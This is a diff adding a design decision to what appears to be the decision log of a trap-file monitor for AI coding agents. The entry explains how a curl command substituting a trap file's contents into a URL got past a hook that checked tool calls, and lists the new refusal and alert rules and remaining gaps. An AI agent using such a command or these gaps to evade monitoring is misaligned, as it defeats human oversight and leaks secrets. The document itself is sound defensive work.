@@ -712,6 +712,28 @@ Any new dependency must be justified in an entry in this file.
 - Linux with systemd only; one protected user.
 - `scripts/test-hardened.sh` runs it all in a container with two users (CI job `hardened`).
 
+## D37 — One command that reads a trap and sends it
+
+**Context.** The hook looked for trap values in tool calls. In `curl "https://x/?d=$(cat <trap file>)"` the shell reads the file after the check, so the value is never in the call: the leak passed, although THREAT_MODEL A1 gave it as the example of what is blocked. Found on December 29, 2026, in a rehearsal; the lab only tested a read, then a separate call. This entry completes D25 and changes one point of D28.
+
+**Decision.**
+- **Refuse** (`trap_file`) a call of any tool outside the local list of D25 (shell, web, MCP, unknown) when one of its strings names the decoy directory (absolute, `~`, `$HOME`) or a trap file as `directory/file`. `Read` and the other local tools stay allowed: what they return can only leave through a later call, which is checked.
+- **Alert** when a program started by an agent opens a trap file (`trap_read_by_agent`). The agent's own reads and searches (`grep`, `rg`, `ugrep`, `ag`, `ack` from a system path) stay information, as in D28.
+- The remaining gap is accepted risk R5, shown in every report.
+
+**Reasons.** The value cannot be known before the command runs, but the path can. The reader's identity covers what the path check misses, after the fact.
+
+**Rejected alternatives.**
+- Refusing the read in FUSE when a shell command makes it: it would prevent R5 too, but the identity of a reader is an indication, not proof (D28), and an unreadable file tells the agent that it is a trap. To be reconsidered if R5 is seen in practice.
+- Matching the directory's name alone: `archive` or `.backup` are ordinary words.
+- Expanding wildcards and variables in the daemon: a partial shell, still easy to get around.
+
+**Consequences.**
+- The refusal tells the agent where the traps are (A9), as the refusal of a trap value already does.
+- Harmless commands that name the directory, such as `ls`, are refused too.
+- A program that detaches from the agent is not seen as started by it (D28): its read stays information.
+- In hardened mode the daemon cannot see executables, so a search by an agent also raises the alert. In degraded mode the reader is unknown: no alert.
+
 ---
 
 ## Verifications performed (December 18, 2026; Claude Code hooks: December 21, 2026)
